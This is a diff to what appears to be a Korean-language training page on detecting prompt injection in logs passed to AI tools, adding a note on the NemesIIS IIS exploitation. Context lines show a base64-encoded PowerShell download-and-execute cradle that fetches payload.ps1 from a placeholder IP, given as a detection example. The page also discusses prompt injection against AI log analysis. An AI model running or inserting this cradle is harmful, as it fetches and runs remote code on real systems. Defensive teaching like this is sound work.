@@ -17890,6 +17890,10 @@
 <div class="language-bash highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>python3<span class="w"> </span>-c<span class="w"> </span><span class="s2">"import base64;print(base64.b64decode('SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADcANwAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkA').decode('utf-16-le'))"</span>
 </span><span id="__span-1-2"><a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a><span class="c1"># IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.77/payload.ps1')</span>
 </span></code></pre></div>
+<div class="admonition example">
+<p class="admonition-title">실제로 이런 모습이었습니다: NemesIIS (2026년 12월)</p>
+<p>이 로그는 가상 예시지만, 같은 달 실제로 일어난 일과 거의 같습니다. IIS 취약점 <strong>NemesIIS</strong>(CVE-2026-142748)가 공개 몇 시간 만에 악용되면서, 전 세계 IIS 서버에서 <code>w3wp.exe</code>가 <code>cmd.exe</code>·<code>whoami.exe</code>를 띄우고 PowerShell 로더로 추가 도구를 내려받는 장면이 관찰됐습니다(<a href="../module-1/#nemesiis">Module 1 사례 연구</a>, <a href="../module-3/#nemesiis-lineage">Module 3 계보</a>). 공격 요청이 들어온 IIS 로그에도 이 모듈과 이어지는 단서가 있었습니다. 요청 경로에 <strong>U+201D(오른쪽 큰따옴표)</strong>와 <strong>U+2028(줄 구분 문자)</strong> 같은 특이한 유니코드 문자가 들어 있었습니다. 2.2절에서 본 것처럼, 로그를 AI에게 넘기기 전 정규화와 비ASCII 문자 경고가 탐지에도 도움이 되는 이유입니다.</p>
+</div>
 <h3 id="spl-injection">4.2. Splunk SPL ① — 로그 속 프롬프트 인젝션 시도 헌팅<a class="headerlink" href="#spl-injection" title="Permanent link">¶</a></h3>
 <div class="language-text highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>index=proxy OR index=web OR index=sysmon earliest=-24h
 </span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a>| eval raw_fields = coalesce(http_user_agent, "") . " " . coalesce(CommandLine, "") . " " . coalesce(TargetFilename, "")
@@ -18651,6 +18655,7 @@ NFKC는 "같은 글자의 다른 표기"(전각, 합자)만 합칩니다. 키릴
 <li><a href="https://www.unicode.org/reports/tr39/">Unicode Technical Standard #39 — Unicode Security Mechanisms (confusables)</a></li>
 <li><a href="https://sigmahq.io/docs/basics/modifiers.html">Sigma — Modifiers specification</a></li>
 <li><a href="https://docs.splunk.com/Documentation/Splunk/latest/SearchReference/CommonEvalFunctions">Splunk Docs — Evaluation functions (urldecode, match)</a></li>
+<li><a href="https://huntress.com/blog/nemesiis-exploitation-iis-aspnet">Huntress — Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET</a></li>
 </ul>
 
 
